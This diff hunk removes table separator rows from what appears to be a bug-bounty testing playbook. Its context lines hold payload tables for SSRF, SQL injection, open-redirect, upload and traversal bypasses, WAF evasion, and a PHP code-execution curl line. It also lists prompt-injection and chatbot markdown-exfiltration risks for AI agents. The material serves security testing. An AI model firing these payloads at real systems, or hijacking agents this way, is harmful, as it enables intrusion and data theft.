@@ -297,7 +297,6 @@ http://localhost:8080     # Admin panel
 ### SSRF IP Bypass Techniques (11 techniques)
 
 | Technique | Example | Notes |
-|---|---|---|
 | Decimal IP | `http://2130706433` | 127.0.0.1 as decimal |
 | Octal IP | `http://0177.0.0.1` | Octal 0177 = 127 |
 | Hex IP | `http://0x7f.0x0.0x0.0x1` | Hex representation |
@@ -421,7 +420,6 @@ grep -rn "mysql_query\|mysqli_query" --include="*.php" | grep "\$"
 
 ### Stack → DBMS (fingerprint before blind testing, or you miss it)
 | Tech signal | DBMS | Blind probe |
-|---|---|---|
 | `.asp`/IIS/ASP.NET | MSSQL | `WAITFOR DELAY '0:0:5'` |
 | `.php`/LAMP | MySQL/MariaDB | `SLEEP(5)` |
 | Java/Spring, `.jsp` | PG/MSSQL/Oracle | `pg_sleep(5)` / `WAITFOR` / `dbms_pipe.receive_message('a',5)` |
@@ -449,7 +447,6 @@ Victim authorizes → their auth code tied to YOUR session → ATO
 ### Open Redirect Bypass Techniques (for OAuth chaining, 11 techniques)
 
 | Technique | Example | Why it works |
-|---|---|---|
 | @ symbol | `https://legit.com@evil.com` | Browser navigates to evil.com |
 | Subdomain abuse | `https://legit.com.evil.com` | evil.com controls subdomain |
 | Protocol tricks | `javascript:alert(1)` | XSS via redirect |
@@ -475,7 +472,6 @@ filename=shell.phtml, shell.pHp, shell.php5   → extension variants
 ### File Upload Bypass Techniques (10 techniques)
 
 | Attack | How | Prevention |
-|---|---|---|
 | Extension bypass | `shell.php.jpg`, `shell.pHp`, `shell.php5` | Allowlist + extract final extension |
 | Null byte | `shell.php%00.jpg` | Sanitize null bytes |
 | Double extension | `shell.jpg.php` | Only allow single extension |
@@ -552,7 +548,6 @@ The WAF sees raw UTF-16 bytes (null-byte interleaved); Busboy decodes it as plai
 **WAF ruleset evolution (CTF progression):**
 
 | Version | New Rule | Bypass |
-|---|---|---|
 | ver.0 | `if ':constructor' in decoded: block()` | UTF-16LE charset on part — decoded string evades check |
 | ver.1 | `if part.filename: continue` (skip file parts) | Add `filename=` to Content-Disposition of payload part |
 | ver.3 | `if part.charset != 'utf-8': block()` | Use Undici (FormData) path — Undici ignores per-part charset |
@@ -610,7 +605,6 @@ Chatbot renders markdown → browser fires GET with sensitive data
 Canonical mapping — single source of truth is `skills/llm-redteam/SKILL.md`. Mirrored here:
 
 | Risk | Description | Hunt |
-|---|---|---|
 | ASI01: Prompt Injection / Goal Hijack | Direct or indirect injection alters agent objectives | Indirect injection via uploaded doc/URL |
 | ASI02: Tool Misuse | Tools used beyond intended scope | SSRF via "fetch this URL", RCE via code tool |
 | ASI03: Privilege Compromise | Agent uses broader perms / admin tokens than the user | No scope enforcement across agents |
@@ -1234,7 +1228,6 @@ Path disclosure only (no secrets)                    = Low/Info (chain to LFI to
 
 ### Where this appears
 | Context | Example targets |
-|---|---|
 | User-customizable CSS / themes | Tumblr, Medium custom CSS, Slack themes, Notion embeds, phpBB themes |
 | HTML email rendering | Gmail, Outlook, Mailchimp (real CVEs across all three) |
 | Forum / CMS rich text | WordPress posts, Confluence custom CSS, MediaWiki user CSS |
@@ -1447,7 +1440,6 @@ curl "https://target/?page=php://input" --data '<?php system("id");?>'
 Traversal filters (naive `str_replace('../','')`, extension append, basename) fall to these:
 
 | Technique | Payload | Why it works |
-|---|---|---|
 | URL-encode dots/slash | `%2e%2e%2f` / `..%2f` / `%2e%2e/` | Filter matches literal `../`, not encoded form |
 | Double URL-encode | `%252e%252e%252f` -> `../` | Outer layer survives a single decode pass, decodes server-side |
 | Nested/self-referencing | `....//` / `..././` / `....\/` | `str_replace('../','')` removes the inner `../`, leaving a valid `../` |
@@ -1519,7 +1511,6 @@ grep -rniE "node-serialize|\.unserialize\(|funcster|serialize-to-js" --include="
 **Wire signatures — fingerprint the blob before you attack it.** Decode any opaque cookie / hidden field / param and look at the first bytes:
 
 | Decoded prefix | Bytes | Format → gadget toolkit |
-|---|---|---|
 | `O:` / `a:` / `s:` | `4f 3a` / `61 3a` | PHP serialized object/array → build POP chain by hand |
 | `rO0AB` (base64) | `ac ed 00 05` raw | Java serialized stream → **ysoserial** |
 | `aced0005` (hex) | same | Java, hex-encoded → ysoserial |
@@ -1648,7 +1639,6 @@ The package-manager resolver prefers **highest version across all configured reg
 
 ### Identifying Padding Oracle Candidates
 | Signal | What it means |
-|---|---|
 | Cookie / token is base64 or hex, decoded length is multiple of 8 or 16 | CBC mode candidate |
 | `__VIEWSTATE` hidden field in form | ASP.NET — classic padding-oracle / ViewState-forgery target |
 | Rails <= 4.0 `_app_session` cookie not signed-then-encrypted | Padding oracle candidate (CVE-2013-0156 lineage) |
@@ -1901,7 +1891,6 @@ Real payload used instead of a benign callback                             = STO
 This class is not testable from a payload list alone. Gather the material first; a test without it is a guess. Shared map: `docs/FEEDERS.md`.
 
 | Source | Take | Why |
-|---|---|---|
 | payload references | `security-arsenal`, wordlists, gf patterns | what to send |
 | engine state | `state/params.txt`, `urls/` | where to send it |
 | vault | prior tests and dead ends | do not repeat |
@@ -1917,7 +1906,6 @@ If a row is empty, that is the finding: write the gap in the ledger and route it
 **It does not:** escalate, chain, prove or report.
 
 | If you need | Load |
-|---|---|
 | the class playbook for a finding | ``total-kill`` (the kill sequencing that picks a class) |
 | the finding needs to get stronger | `escalation-on-landing` |
 | the payload will not land | `exploit-completion` |
